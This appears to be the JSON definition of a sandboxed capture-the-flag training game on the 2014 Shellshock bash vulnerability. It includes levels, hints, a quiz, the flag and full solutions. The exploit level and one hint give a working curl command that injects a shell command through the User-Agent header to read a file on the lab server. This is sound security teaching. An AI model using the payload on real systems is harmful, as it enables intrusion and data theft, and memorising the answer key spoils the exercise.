@@ -1,0 +1,194 @@
+{
+  "title" : "WMG Shellshock - CVE-2014-6271",
+  "description" : "Exploit the Shellshock vulnerability in a vulnerable bash CGI script",
+  "prerequisites" : [ ],
+  "outcomes" : [ "Understand CVE-2014-6271 Shellshock vulnerability", "Learn to exploit bash environment variable injection via HTTP headers", "Understand CGI script security risks" ],
+  "state" : "UNRELEASED",
+  "show_stepper_bar" : true,
+  "levels" : [ {
+    "title" : "Introduction",
+    "level_type" : "INFO_LEVEL",
+    "order" : 0,
+    "estimated_duration" : 0,
+    "content" : "# General information: please read carefully\n\n* The solution of a level **will be required** in the further levels. Do not try to skip ahead. If you reveal a solution to the level, complete all the steps, you will need them later.\n* If you get stuck during the game, feel free to use Google.\n* This game is for educational purposes only. Unauthorized use of the tools that are incorporated into the game is illegal. The story is fictitious.\n\n# Storyline intro\n\nWelcome back to WMG! Now that you have proven yourself on the security team at Warwick Manufacturing Group, your manager has handed you something juicier.\n\nDuring a routine asset inventory, someone stumbled on a server nobody could quite account for -- a dusty little web box tucked away in a corner of the internal network, quietly serving a \"status\" page. It has clearly been running untouched for years. Nobody patches it, nobody logs into it, and nobody remembers who set it up. The kind of forgotten machine that keeps CISOs awake at night.\n\nYou pull up its software versions and your stomach drops: it is running an ancient build of **bash**, the Unix shell -- old enough to predate one of the most infamous bugs of the last decade. If that shell is reachable through the web server's CGI scripts, the whole box is a sitting duck.\n\nYour job is to prove it. Attack the server the way a real adversary would -- from your Kali workstation, over the network -- and pull a flag out of a file that you should never have been able to reach.\n\n# What is Shellshock?\n\n**Shellshock (CVE-2014-6271)**, disclosed in September 2014, is a flaw in how the bash shell handles environment variables. Bash allowed you to store a *function* inside an environment variable -- but because of a parsing bug, it would also execute any commands you tacked on *after* the function definition.\n\nWhy does that matter for a web server? When Apache runs a CGI script, it copies incoming HTTP request data -- including headers like `User-Agent` -- into environment variables and then invokes bash. So an attacker can smuggle a command inside a header like this:\n\n```\nUser-Agent: () { :; }; <command to run>\n```\n\nThe magic string `() { :; };` looks like a harmless empty bash function. On a vulnerable bash, everything after it runs on the server -- as whatever user the web server runs as. No password, no login: just a carefully crafted HTTP header. That is what you are about to do."
+  }, {
+    "title" : "Get Access",
+    "level_type" : "ACCESS_LEVEL",
+    "order" : 1,
+    "estimated_duration" : 2,
+    "passkey" : "start",
+    "cloud_content" : "# Connect to your attacker machine\n\nYou will be working from a **Kali Linux** attacker machine located at `10.1.28.23`.\n\nOpen a terminal and connect to it over SSH using the credentials provided to you by the training platform (shown in the sandbox access details):\n\n```\nssh <username>@10.1.28.23\n```\n\nOnce you are logged in, you have everything you need: Kali ships with `nmap`, `curl` and everything else required for this engagement.\n\nYour target for this engagement is the internal web server at `10.1.28.10`. Do **not** scan or attack anything outside this sandbox.\n\nWhen you are connected and ready, submit the passkey **`start`** to continue.",
+    "local_content" : "You will be working from a Kali Linux attacker machine at `10.1.28.23`. Open a terminal on it. The target web server is at `10.1.28.10`. When ready, submit the passkey `start` to continue."
+  }, {
+    "title" : "Discover the Web Server",
+    "level_type" : "TRAINING_LEVEL",
+    "order" : 2,
+    "estimated_duration" : 5,
+    "answer" : "80",
+    "answer_variable_name" : null,
+    "content" : "Before you can attack a service, you need to know it is actually there. From your Kali machine, scan the target server at `10.1.28.10` and identify which services it is exposing.\n\nYou are specifically looking for the web server you will attack. Find the port it is listening on.\n\nThe flag for this level is the port number on which the web server is running on the target server.",
+    "solution" : "```\nkali@attacker:~$ nmap 10.1.28.10\n\nPORT   STATE SERVICE\n80/tcp open  http\n```\n\nThe web server is running on port `80`.",
+    "solution_penalized" : true,
+    "hints" : [ {
+      "title" : "How do I scan the target?",
+      "content" : "Use nmap to scan the target: `nmap 10.1.28.10`",
+      "hint_penalty" : 2,
+      "order" : 0
+    }, {
+      "title" : "Which service am I looking for?",
+      "content" : "Look for the HTTP service in the results.",
+      "hint_penalty" : 4,
+      "order" : 1
+    } ],
+    "incorrect_answer_limit" : 10,
+    "attachments" : [ ],
+    "max_score" : 15,
+    "reference_solution" : [ ],
+    "mitre_techniques" : [ {
+      "technique_key" : "TA0007.T1046"
+    } ],
+    "expected_commands" : [ "nmap" ]
+  }, {
+    "title" : "Find the Vulnerable CGI Script",
+    "level_type" : "TRAINING_LEVEL",
+    "order" : 3,
+    "estimated_duration" : 5,
+    "answer" : "/cgi-bin/status.cgi",
+    "answer_variable_name" : null,
+    "content" : "Good work -- the web server is running on port `80`. Web servers often expose **CGI scripts**: small programs the server runs to generate a response. CGI scripts are exactly what Shellshock abuses, so finding one is your next step.\n\nCGI scripts traditionally live under the `/cgi-bin/` path. Use `curl` from your Kali machine to probe the server and find the status script it is serving.\n\nThe flag for this level is the path to the CGI script (for example, `/cgi-bin/something.cgi`).",
+    "solution" : "```\nkali@attacker:~$ curl http://10.1.28.10/cgi-bin/status.cgi\nServer status: OK\nUptime check: nominal\n```\n\nThe CGI script is located at `/cgi-bin/status.cgi`.",
+    "solution_penalized" : true,
+    "hints" : [ {
+      "title" : "Where do CGI scripts live?",
+      "content" : "CGI scripts are usually found in the `/cgi-bin/` directory.",
+      "hint_penalty" : 3,
+      "order" : 0
+    }, {
+      "title" : "What is the exact command?",
+      "content" : "Try: `curl http://10.1.28.10/cgi-bin/status.cgi`",
+      "hint_penalty" : 5,
+      "order" : 1
+    } ],
+    "incorrect_answer_limit" : 10,
+    "attachments" : [ ],
+    "max_score" : 20,
+    "reference_solution" : [ ],
+    "expected_commands" : [ "curl" ]
+  }, {
+    "title" : "Exploit Shellshock",
+    "level_type" : "TRAINING_LEVEL",
+    "order" : 4,
+    "estimated_duration" : 10,
+    "answer" : "WMG{sh3llsh0ck_cve_2014_6271_env_vars_are_scary}",
+    "answer_variable_name" : null,
+    "content" : "You have found a live CGI script at `/cgi-bin/status.cgi`, and you know the server runs an ancient, vulnerable bash. Time to put the two together.\n\nShellshock lets you run arbitrary commands by hiding them inside an HTTP header that Apache passes into bash as an environment variable. Craft a malicious `User-Agent` header that, after the empty-function trick `() { :; };`, runs a command to read the flag file at `/opt/flag.txt`.\n\nThe flag for this level is the contents of `/opt/flag.txt`.",
+    "solution" : "```\nkali@attacker:~$ curl -H 'User-Agent: () { :; }; echo; /bin/cat /opt/flag.txt' http://10.1.28.10/cgi-bin/status.cgi\nWMG{sh3llsh0ck_cve_2014_6271_env_vars_are_scary}\n```\n\nThe `() { :; };` string is parsed by the vulnerable bash as an environment-variable function definition; everything after it is executed on the server as the `www-data` user, which is allowed to read the flag.",
+    "solution_penalized" : true,
+    "hints" : [ {
+      "title" : "Which header is vulnerable?",
+      "content" : "Shellshock exploits how bash processes the `User-Agent` HTTP header when it is passed into a CGI script.",
+      "hint_penalty" : 5,
+      "order" : 0
+    }, {
+      "title" : "What does the payload look like?",
+      "content" : "The payload format is: `() { :; }; <command>`",
+      "hint_penalty" : 8,
+      "order" : 1
+    }, {
+      "title" : "Give me the full command",
+      "content" : "Full command: `curl -H 'User-Agent: () { :; }; echo; /bin/cat /opt/flag.txt' http://10.1.28.10/cgi-bin/status.cgi`",
+      "hint_penalty" : 12,
+      "order" : 2
+    } ],
+    "incorrect_answer_limit" : 10,
+    "attachments" : [ ],
+    "max_score" : 40,
+    "reference_solution" : [ ],
+    "mitre_techniques" : [ {
+      "technique_key" : "TA0002.T1203"
+    } ],
+    "expected_commands" : [ "curl" ]
+  }, {
+    "title" : "Knowledge Check",
+    "level_type" : "ASSESSMENT_LEVEL",
+    "order" : 5,
+    "estimated_duration" : 5,
+    "instructions" : "Answer the following questions to check your understanding of the Shellshock vulnerability you just exploited and how to defend against it.",
+    "assessment_type" : "QUESTIONNAIRE",
+    "questions" : [ {
+      "answer_required" : true,
+      "order" : 0,
+      "points" : 0,
+      "penalty" : 0,
+      "question_type" : "MCQ",
+      "text" : "What year was Shellshock discovered?",
+      "choices" : [ {
+        "order" : 0,
+        "text" : "2012",
+        "correct" : false
+      }, {
+        "order" : 1,
+        "text" : "2014",
+        "correct" : true
+      }, {
+        "order" : 2,
+        "text" : "2016",
+        "correct" : false
+      }, {
+        "order" : 3,
+        "text" : "2018",
+        "correct" : false
+      } ]
+    }, {
+      "answer_required" : true,
+      "order" : 1,
+      "points" : 0,
+      "penalty" : 0,
+      "question_type" : "MCQ",
+      "text" : "Which HTTP header was exploited in this exercise?",
+      "choices" : [ {
+        "order" : 0,
+        "text" : "Content-Type",
+        "correct" : false
+      }, {
+        "order" : 1,
+        "text" : "Authorization",
+        "correct" : false
+      }, {
+        "order" : 2,
+        "text" : "User-Agent",
+        "correct" : true
+      }, {
+        "order" : 3,
+        "text" : "Accept",
+        "correct" : false
+      } ]
+    }, {
+      "answer_required" : true,
+      "order" : 2,
+      "points" : 0,
+      "penalty" : 0,
+      "question_type" : "MCQ",
+      "text" : "What is the best defence against Shellshock?",
+      "choices" : [ {
+        "order" : 0,
+        "text" : "Install a firewall",
+        "correct" : false
+      }, {
+        "order" : 1,
+        "text" : "Patch bash to a non-vulnerable version",
+        "correct" : true
+      }, {
+        "order" : 2,
+        "text" : "Disable HTTP",
+        "correct" : false
+      }, {
+        "order" : 3,
+        "text" : "Use HTTPS",
+        "correct" : false
+      } ]
+    } ]
+  } ],
+  "estimated_duration" : 30,
+  "variant_sandboxes" : false
+}
